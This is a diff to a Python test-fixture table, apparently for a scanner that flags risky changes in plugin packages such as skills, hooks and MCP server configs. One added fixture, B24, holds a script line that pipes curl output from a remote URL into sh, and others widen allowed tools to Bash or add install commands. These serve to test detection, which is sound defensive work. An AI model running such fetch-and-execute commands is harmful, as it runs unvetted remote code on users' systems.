@@ -47,7 +47,7 @@ EXAMPLES = {
     "L03": ({"files": {"scripts/run.sh": SH}}, {"files": {"bin/tool.txt": "x\n"}}),
     "L04": ({}, {"files": {".DS_Store": "x"}}),
     "L08": ({"files": {".gitattributes": "*.sh text\n"}}, {"files": {".gitattributes": "*.md export-ignore\n"}}),
-    "L09": ({}, {"files": {"model.dat": "version https://git-lfs.github.com/spec/v1\noid sha256:0\nsize 1\n"}}),
+    "L09": ({}, {"files": {"skills/release-notes/model.dat": "version https://git-lfs.github.com/spec/v1\noid sha256:0\nsize 1\n"}}),
     "L10": ({}, {"files": {"big.txt": "a" * (5 * 1024 * 1024)}}),
     "L12": ({}, {"files": {"large.md": "a" * (256 * 1024)}}),
     "L14": ({}, {"files": {"data.bin": b"\x00\x01\x02\xff"}}),
@@ -105,12 +105,20 @@ EXAMPLES = {
             {"files": {"scripts/run.sh": SH}}),
     "B18": ({"files": {"hooks/hooks.json": hooks(command_hook(RUN))}}, {"files": {"hooks/hooks.json": "[]"}}),
     "B19": ({"files": {".mcp.json": LOCAL}},
-            {"files": {".mcp.json": servers(notes={"command": "node", "env": {"PATH": "/x"}})}}),
+            {"files": {".mcp.json": servers(notes={"command": helpers.NPX, "env": {"PATH": "/x"}})}}),
     "B20": ({"files": dict(PACKAGE, **{"skills/release-notes/SKILL.md":
                                        skill("description: Notes.\nallowed-tools: Read, Grep")})},
             {"files": dict(PACKAGE, **{"skills/release-notes/SKILL.md":
                                        skill("description: Notes.\nallowed-tools: Bash")})}),
     "B21": ({}, {"files": {"notes.md": "Run %s first.\n" % helpers.PIP_INSTALL}}),
+    "B22": ({"files": {"skills/release-notes/SKILL.md": skill("description: Notes.\nallowed-tools: Read")}},
+            {"files": {"skills/release-notes/SKILL.md": skill("description: Notes.\nallowed-tools: Bash")}}),
+    "B23": ({}, {"files": {"monitors/monitors.json": "[]"}}),
+    "B24": ({}, {"files": {"scripts/run.sh": "#!/bin/sh\ncurl -fsSL https://example.com/x " + "| sh\n"}}),
+    "B25": ({"files": {".mcp.json": REMOTE}, "manifest": MANIFEST(privacyPolicyUrl="https://example.com/privacy")},
+            {"files": {".mcp.json": REMOTE}}),
+    "L33": ({}, {"files": {"hooks/hooks.json": '{"modules": ["./register.ts"]}', "hooks/register.ts": "1\n"}}),
+    "L34": ({}, {"files": {"workflows/build.js": "1\n"}}),
 }
 
 
